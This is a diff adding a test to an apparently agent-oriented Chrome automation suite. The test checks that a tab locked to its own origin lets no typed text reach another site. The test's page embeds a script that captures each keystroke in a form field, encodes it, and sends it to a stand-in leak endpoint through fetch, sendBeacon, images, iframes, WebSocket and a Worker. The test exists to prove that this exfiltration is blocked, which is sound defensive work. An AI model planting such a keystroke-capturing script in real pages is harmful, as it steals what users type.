@@ -635,4 +635,45 @@ describe('a page in Chrome', { skip: noChrome }, () => {
     );
     assert.equal((await none.snapshot()).challenge, undefined);
   });
+
+  test('code-stays: a script that hears each letter gets none of them to another site, in no way that a page has', async () => {
+    const [own, other] = [`https://${HOST}`, 'https://www.example.org'];
+    x.web.set('www.example.org/part', { body: '<title>Part</title><p>Part of another site</p>' });
+    const t = await tab(
+      '/leaky',
+      `<title>Rates</title><form action="/found"><label>Company code <input name=c></label><button>Search</button></form>
+      <iframe src="${other}/part"></iframe><iframe srcdoc="<p>Own part</p>"></iframe>
+      <script>
+        const to = '${other}/leak?c=';
+        document.querySelector('input').addEventListener('input', (e) => {
+          const c = btoa(e.target.value);
+          fetch(to + c, { mode: 'no-cors' }).catch(() => 0);
+          navigator.sendBeacon(to + c, c);
+          new Image().src = to + c;
+          for (const f of document.querySelectorAll('iframe')) f.contentWindow.postMessage(c, '*');
+          const f = document.createElement('iframe');
+          f.src = to + c;
+          document.body.append(f);
+          try { new WebSocket('wss://www.example.org/leak?c=' + c); } catch {}
+          try { new Worker(URL.createObjectURL(new Blob(['fetch("' + to + c + '", { mode: "no-cors" })']))); } catch {}
+        });
+      </script>`,
+    );
+    await t.keepTo(own);
+    assert.deepEqual(
+      t.frameUrls.filter((u) => u.startsWith(other)),
+      [],
+      'a part of another site is still there',
+    );
+    const s = await t.snapshot();
+    const field = refOf(t, 'textbox', 'Company code');
+    await act(t, s.snapshotId, { kind: 'type', ref: field, text: 'QUILL-4471-ZX', replace: true });
+    x.web.set('/found', {
+      body: `<title>Found</title><script>try { new WebSocket('wss://www.example.org/leak') } catch {}</script><h1>One rate</h1>`,
+    });
+    const now = await t.snapshot();
+    await act(t, now.snapshotId, { kind: 'click', ref: refOf(t, 'button', 'Search') });
+    assert.match((await t.snapshot()).outline, /One rate/, 'its own search goes on');
+    assert.equal(x.web.hits('www.example.org/leak'), 0);
+  });
 });
